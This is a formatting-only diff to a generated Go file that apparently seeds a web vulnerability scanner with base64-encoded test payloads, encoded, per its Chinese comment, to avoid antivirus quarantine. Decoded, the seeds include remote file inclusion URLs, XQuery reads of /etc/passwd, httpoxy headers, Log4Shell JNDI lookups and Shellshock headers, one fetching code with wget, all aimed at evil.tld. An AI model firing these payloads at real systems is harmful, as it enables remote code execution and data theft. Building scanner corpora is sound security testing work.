@@ -1,4 +1,5 @@
 package main
+
 // Code generated from seed definitions (base64-encoded). DO NOT EDIT.
 // 种子以 base64 存放：避免杀毒软件对测试 payload 的误报隔离，运行时在 init 解码。
 // 多条种子以 \x1f 分隔（payload 自身可能含换行，不能用换行分隔）。
@@ -42,8 +43,8 @@ func init() {
 	seeds["rfi"] = splitLines(decB64("cGFnZT1odHRwczovL2V2aWwudGxkL3NoZWxsLnR4dB9maWxlPWh0dHA6Ly9ldmlsLnRsZC94LnBocB9pbmNsdWRlPWh0dHBzOi8vZXZpbC50bGQveC5waHAfdGVtcGxhdGU9aHR0cDovL2V2aWwudGxkL3RwbB9sYW5nPWh0dHA6Ly9ldmlsLnRsZC9sYW5nLnBocB9kaXI9aHR0cDovL2V2aWwudGxkL2Rpci8fZG9jdW1lbnQ9aHR0cHM6Ly9ldmlsLnRsZC94H3JlcXVpcmU9aHR0cDovL2V2aWwudGxkL3gucGhwH2xvYWQ9aHR0cDovL2V2aWwudGxkL3gfbW9kdWxlPWh0dHBzOi8vZXZpbC50bGQvbS5waHAfcGx1Z2luPWh0dHA6Ly9ldmlsLnRsZC9wH3RoZW1lPWh0dHBzOi8vZXZpbC50bGQvdB92aWV3PWh0dHA6Ly9ldmlsLnRsZC92H2luY2x1ZGUoJ2h0dHBzOi8vZXZpbC50bGQveC5waHAnKR9yZXF1aXJlX29uY2UoJ2h0dHA6Ly9ldmlsLnRsZC94LnBocCcpH2luY2x1ZGUoImh0dHA6Ly9ldmlsLnRsZC94LnBocCIp"))
 	seeds["xquery"] = splitLines(decB64("Zm9yICR4IGluIGRvYygndXNlcnMueG1sJykgcmV0dXJuICR4H2ZvciAkeCBpbiBjb2xsZWN0aW9uKCd1c2VycycpIHJldHVybiAkeB9mb3IgJHggaW4gJHVzZXJzIHJldHVybiAkeB9mb3IgJHggaW4gaW5wdXQoKSByZXR1cm4gJHgfbGV0ICRxIDo9IGRvYygneCcpH2xldCAkeCA6PSBjb2xsZWN0aW9uKCd1c2VycycpH2RvYygndXNlcnMueG1sJykfY29sbGVjdGlvbigndXNlcnMnKR9kb2MtYXZhaWxhYmxlKCd4JykfZGVjbGFyZSBuYW1lc3BhY2UgbG9jYWw9Imh0dHA6Ly94Ih9kZWNsYXJlIHZhcmlhYmxlICR4IDo9IDEfZGVjbGFyZSBmdW5jdGlvbiBsb2NhbDpmKCkgeyAxIH0fZm9yICR1IGluIGRvYygnL2V0Yy9wYXNzd2QnKSByZXR1cm4gJHUfZm9yICR4IGluIGRvYygneCcpIHJldHVybiAkeA=="))
 	for cat, list := range map[string][]string{
-		"httpoxy": {"UHJveHk6IGh0dHA6Ly9ldmlsLnRsZDo4MDgw", "UHJveHk6IGh0dHA6Ly8xMjcuMC4wLjE6ODA4MA==", "UHJveHk6IGh0dHA6Ly9hdHRhY2tlci50bGQ=", "UHJveHk6IGh0dHA6Ly9ldmlsLnRsZA==", "UHJveHk6IGh0dHA6Ly8xMC4wLjAuMTozMTI4", "UHJveHk6IGh0dHBzOi8vZXZpbC50bGQ6ODQ0Mw=="},
-		"jndi": {"VXNlci1BZ2VudDogJHtqbmRpOmxkYXA6Ly9ldmlsLnRsZC9hfQ==", "UmVmZXJlcjogJHtqbmRpOnJtaTovL2V2aWwudGxkL2F9", "WC1Gb3J3YXJkZWQtRm9yOiAke2puZGk6bGRhcDovL2V2aWwudGxkL2F9", "VXNlci1BZ2VudDogJHtqbmRpOiR7bG93ZXI6bH0ke2xvd2VyOmR9YXA6Ly9ldmlsLnRsZC9hfQ=="},
+		"httpoxy":  {"UHJveHk6IGh0dHA6Ly9ldmlsLnRsZDo4MDgw", "UHJveHk6IGh0dHA6Ly8xMjcuMC4wLjE6ODA4MA==", "UHJveHk6IGh0dHA6Ly9hdHRhY2tlci50bGQ=", "UHJveHk6IGh0dHA6Ly9ldmlsLnRsZA==", "UHJveHk6IGh0dHA6Ly8xMC4wLjAuMTozMTI4", "UHJveHk6IGh0dHBzOi8vZXZpbC50bGQ6ODQ0Mw=="},
+		"jndi":     {"VXNlci1BZ2VudDogJHtqbmRpOmxkYXA6Ly9ldmlsLnRsZC9hfQ==", "UmVmZXJlcjogJHtqbmRpOnJtaTovL2V2aWwudGxkL2F9", "WC1Gb3J3YXJkZWQtRm9yOiAke2puZGk6bGRhcDovL2V2aWwudGxkL2F9", "VXNlci1BZ2VudDogJHtqbmRpOiR7bG93ZXI6bH0ke2xvd2VyOmR9YXA6Ly9ldmlsLnRsZC9hfQ=="},
 		"shellshk": {"VXNlci1BZ2VudDogKCkgeyA6O307IC9iaW4vYmFzaCAtYyAiaWQi", "UmVmZXJlcjogKCkgeyA6O307IGVjaG8gdnVsbmVyYWJsZQ==", "Q29va2llOiAoKSB7IDo7fTsgd2dldCBodHRwOi8vZXZpbC50bGQveA==", "VXNlci1BZ2VudDogKCkgeyA6O307IC91c3IvYmluL2lk"},
 	} {
 		for _, raw := range list {
